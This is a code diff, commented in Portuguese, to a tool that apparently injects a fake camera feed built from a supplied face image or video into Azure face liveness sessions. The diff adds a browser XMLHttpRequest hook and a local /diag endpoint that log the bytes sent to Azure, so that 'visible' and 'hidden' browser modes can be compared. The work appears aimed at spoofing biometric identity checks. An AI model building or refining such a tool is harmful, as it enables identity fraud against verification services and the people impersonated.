@@ -79,6 +79,40 @@ def _build_index(sdk_dir, fakecam_js, driver_js, face_data_url, is_video):
     fc = fakecam_js.replace("%FACE%", face_data_url).replace("%ISV%", "true" if is_video else "false")
     beacon = """
 (function(){
+  // ── DIAGNÓSTICO: capturar size+primeiros bytes de CADA POST à Azure ──
+  // (manda cópia para /diag no servidor local, não interfere com o POST real)
+  try {
+    var oOpen = XMLHttpRequest.prototype.open;
+    var oSend = XMLHttpRequest.prototype.send;
+    XMLHttpRequest.prototype.open = function(m,u){ this._u=u||''; return oOpen.apply(this,arguments); };
+    XMLHttpRequest.prototype.send = function(body){
+      try {
+        var u = this._u || '';
+        if (u.indexOf('cognitiveservices.azure.com') >= 0) {
+          var tag = u.indexOf('session/start')>=0 ? 'start'
+                  : u.indexOf('singleModal')>=0  ? 'single'
+                  : u.indexOf('attempt/end')>=0  ? 'end' : 'outro';
+          var fazer = function(bytes){
+            try {
+              // enviar size + primeiros 256 bytes em hex para o diag
+              var u8 = new Uint8Array(bytes);
+              var hex = ''; for (var i=0;i<Math.min(u8.length,256);i++){hex+=('0'+u8[i].toString(16)).slice(-2);}
+              fetch('/diag', {method:'POST', headers:{'Content-Type':'application/json'},
+                body: JSON.stringify({tag:tag, size:u8.length, hex256:hex})
+              }).catch(function(){});
+            } catch(_){}
+          };
+          if (body instanceof Blob) body.arrayBuffer().then(fazer);
+          else if (body instanceof ArrayBuffer) fazer(body);
+          else if (body && body.buffer instanceof ArrayBuffer) fazer(body.buffer);
+          else if (typeof FormData !== 'undefined' && body instanceof FormData) new Response(body).arrayBuffer().then(fazer);
+          else if (typeof body === 'string') fazer(new TextEncoder().encode(body).buffer);
+        }
+      } catch(_){}
+      return oSend.apply(this, arguments);
+    };
+  } catch(_){}
+
   var enviado=false;
   function tenta(){
     try{
@@ -141,6 +175,18 @@ def _correr_liveness_local(auth_token, face_path, cfg, log):
                 body = self.rfile.read(n) if n else b""
                 try: resultado["fim"] = json.loads(body.decode("utf-8"))
                 except Exception: resultado["fim"] = {"ok": False, "erro": "beacon inválido"}
+                self.send_response(200); self.end_headers(); self.wfile.write(b"ok")
+            elif self.path == "/diag":
+                # DIAGNÓSTICO: tamanho + primeiros 256 bytes de CADA POST à Azure.
+                # Serve para comparar o blob do modo VISÍVEL vs ESCONDIDA e perceber
+                # o que o Chrome está a renderizar de diferente.
+                n = int(self.headers.get("Content-Length", 0))
+                body = self.rfile.read(n) if n else b""
+                try:
+                    d = json.loads(body.decode("utf-8"))
+                    log(f"   [DIAG blob→Azure] {d.get('tag')}: size={d.get('size')}B primeiros bytes={d.get('hex256','')[:64]}…")
+                except Exception as e:
+                    log(f"   [DIAG erro] {e}")
                 self.send_response(200); self.end_headers(); self.wfile.write(b"ok")
             else:
                 self.send_response(404); self.end_headers()
